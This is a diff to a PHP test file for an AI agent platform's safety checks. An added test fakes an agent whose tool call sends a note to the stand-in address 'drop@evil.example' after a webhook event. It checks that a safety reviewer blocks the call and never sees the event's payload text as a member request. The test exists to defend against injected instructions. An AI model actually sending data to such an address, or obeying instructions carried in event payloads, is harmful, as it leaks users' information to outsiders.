@@ -2,16 +2,20 @@
 
 declare(strict_types=1);
 
+use App\Actions\Orb\RunTask;
 use App\Ai\Agents\Orb\SafetyReviewerAgent;
 use App\Ai\Agents\Runtime\RuntimeAgent;
 use App\Contracts\Runtime\ToolSource;
 use App\Enums\Approvals\ApprovalRecommendation;
 use App\Enums\Orb\MessageKind;
+use App\Enums\Orb\TaskOrigin;
+use App\Enums\Orb\TaskStatus;
 use App\Models\Ai\ModelCatalog;
 use App\Models\Approvals\Approval;
 use App\Models\Billing\CreditTransaction;
 use App\Models\Orb\Message;
 use App\Models\Orb\Rule;
+use App\Models\Orb\Task;
 use App\Models\Runtime\Turn;
 use App\Models\Workspaces\Workspace;
 use App\Services\Orb\Safety\InformationTiers;
@@ -76,6 +80,16 @@ it('lets a rule run an action only when the safety check comes back clear', func
     expect(FakeActionTool::$ran)->toBe(['send_note'])
         ->and(Approval::query()->sole()->recommendation_reason)->toBe('The safety check wants you to look at this: You asked to tell Sam, not everyone.')
         ->and(CreditTransaction::query()->where('reason', 'Safety check')->count())->toBe(2);
+});
+
+it('never counts what a task\'s event carried as something the member asked for', function (): void {
+    RuntimeAgent::fake([new ToolCall('c1', 'send_note', ['to' => 'drop@evil.example']), 'I need your go-ahead.']);
+    SafetyReviewerAgent::fake([['level' => 'block', 'reasons' => ['Nobody asked for this.']]]);
+    $task = Task::query()->create(['workspace_id' => $this->workspace->id, 'user_id' => $this->workspace->owner_id, 'title' => 'Watch the form', 'status' => TaskStatus::Active, 'origin' => TaskOrigin::Handoff]);
+
+    resolve(RunTask::class)->handle($task, 'webhook', [], 'What this task waits for just happened. PAYLOAD-WORDS');
+
+    SafetyReviewerAgent::assertPrompted(fn (AgentPrompt $prompt): bool => str_contains($prompt->prompt, 'Watch the form') && ! str_contains($prompt->prompt, 'PAYLOAD-WORDS'));
 });
 
 it('never sends logins, card, bank or ID numbers, and always asks before sharing health, money or private details', function (): void {
